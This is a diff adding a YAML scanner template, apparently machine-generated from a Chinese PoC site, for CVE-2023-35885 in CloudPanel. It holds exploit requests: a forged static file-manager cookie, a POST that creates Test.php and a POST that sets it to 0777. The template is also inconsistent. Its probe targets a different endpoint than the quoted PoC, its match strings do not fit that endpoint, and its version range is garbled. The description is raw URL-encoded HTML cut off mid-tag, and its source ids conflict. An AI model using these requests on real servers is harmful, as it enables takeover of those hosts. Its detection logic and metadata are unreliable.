@@ -1,0 +1,122 @@
+Id:
+VulnIde: 'vuln-Tss-6126'
+Name: 'CloudPanel makefile 任意文件上传漏洞 CVE-2023-35885'
+CVEId: 'CVE-2023-35885'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/file-manager/backend/permissions'
+    Headers: |-
+      Accept: */*
+      Cookie: clp-fm=ZGVmNTAyMDA5NjM3ZTZiYTlmNzQ3MDU1YTNhZGVlM2IxODczMTBjYjYwOTFiNDRmNmZjYTFjZjRiNmFhMTEwOTRiMmNiNTA5Zjc2YjY1ZGRkOWIwMGZmNjE2YWUzOTFiOTM5MDg0Y2U5YzBlMmM5ZTJlNGI3ZTM3NzQ1OTk2MjAxNTliOWUxYjE1ZWVlODYxNGVmOWVkZDVjMjFmYWZkYjczZDFhNGZhOGMyMmQyMmViMGM2YTkwYTE4ZDEzOTdkMmI4YWMwZmI0YWYyNTRmMjUzOTJlNzNiMGM4OWJmZTU0ZDA1NTIwYTJmMjI0MmM2NmQyOWJjNzJlZGExODA0NzBkZmU3YTRkYTM=
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      id=/htdocs/app/files/public/Test.php&permissions=0777
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CloudPanel makefile 任意文件上传漏洞 CVE-2023-35885
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECloudPanel makefile 任意文件上传漏洞 CVE-2023-35885%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3ECloudPanel是一个免费的基于PHP的高性能服务器控制面板，具有轻量级组件和现代功能，易于使用，且支持多个PHP版本，提供多语言版本切换。%3C/p%3E
+  %3Cp%3ECloudPanel makefile 接口存在任意文件上传漏洞，攻击者通过漏洞可以获取服务器权限。%3C/p%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cp%3Ecloudpanel 2.0.0 >= 2.3.0%3C/p%3E
+  %3Ch2%3E网络测绘%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Etitle=="CloudPanel | Log In"
+  %3C/pre%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E登陆页面%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664510683692.png" alt="image"%3E%3C/p%3E
+  %3Cp%3Epoc%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /file-manager/backend/makefile HTTP/1.1
+  Host: 
+  Accept: */*
+  Connection: keep-alive
+  Cookie: clp-fm=ZGVmNTAyMDA5NjM3ZTZiYTlmNzQ3MDU1YTNhZGVlM2IxODczMTBjYjYwOTFiNDRmNmZjYTFjZjRiNmFhMTEwOTRiMmNiNTA5Zjc2YjY1ZGRkOWIwMGZmNjE2YWUzOTFiOTM5MDg0Y2U5YzBlMmM5ZTJlNGI3ZTM3NzQ1OTk2MjAxNTliOWUxYjE1ZWVlODYxNGVmOWVkZDVjMjFmYWZkYjczZDFhNGZhOGMyMmQyMmViMGM2YTkwYTE4ZDEzOTdkMmI4YWMwZmI0YWYyNTRmMjUzOTJlNzNiMGM4OWJmZTU0ZDA1NTIwYTJmMjI0MmM2NmQyOWJjNzJlZGExODA0NzBkZmU3YTRkYTM=
+  Content-Length: 54
+  Content-Type: application/x-www-form-urlencoded
+  id=/htdocs/app/files/public/&name=Test.php
+  %3C/pre%3E
+  %3Cp%3E%3Cimg
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-11562）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111562
+  https://poc.xsssql.com/ueditor/php/upload/image/20240629/1719664510683692.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240629/1719664510928283.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240629/1719664511513354.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CloudPanel makefile 任意文件上传漏洞 CVE-2023-35885
+    Description: |
+      【语料描述】CloudPanel makefile 任意文件上传漏洞 CVE-2023-35885
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECloudPanel makefile 任意文件上传漏洞 CVE-2023-35885%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3ECloudPanel是一个免费的基于PHP的高性能服务器控制面板，具有轻量级组件和现代功能，易于使用，且支持多个PHP版本，提供多语言版本切换。%3C/p%3E
+      %3Cp%3ECloudPanel makefile 接口存在任意文件上传漏洞，攻击者通过漏洞可以获取服务器权限。%3C/p%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cp%3Ecloudpanel 2.0.0 >= 2.3.0%3C/p%3E
+      %3Ch2%3E网络测绘%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Etitle=="CloudPanel | Log In"
+      %3C/pre%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E登陆页面%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664510683692.png" alt="image"%3E%3C/p%3E
+      %3Cp%3Epoc%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /file-manager/backend/makefile HTTP/1.1
+      Host: 
+      Accept: */*
+      Connection: keep-alive
+      Cookie: clp-fm=ZGVmNTAyMDA5NjM3ZTZiYTlmNzQ3MDU1YTNhZGVlM2IxODczMTBjYjYwOTFiNDRmNmZjYTFjZjRiNmFhMTEwOTRiMmNiNTA5Zjc2YjY1ZGRkOWIwMGZmNjE2YWUzOTFiOTM5MDg0Y2U5YzBlMmM5ZTJlNGI3ZTM3NzQ1OTk2MjAxNTliOWUxYjE1ZWVlODYxNGVmOWVkZDVjMjFmYWZkYjczZDFhNGZhOGMyMmQyMmViMGM2YTkwYTE4ZDEzOTdkMmI4YWMwZmI0YWYyNTRmMjUzOTJlNzNiMGM4OWJmZTU0ZDA1NTIwYTJmMjI0MmM2NmQyOWJjNzJlZGExODA0NzBkZmU3YTRkYTM=
+      Content-Length: 54
+      Content-Type: application/x-www-form-urlencoded
+      id=/htdocs/app/files/public/&name=Test.php
+      %3C/pre%3E
+      %3Cp%3E%3Cimg
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-11562）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-11562)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-11562). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
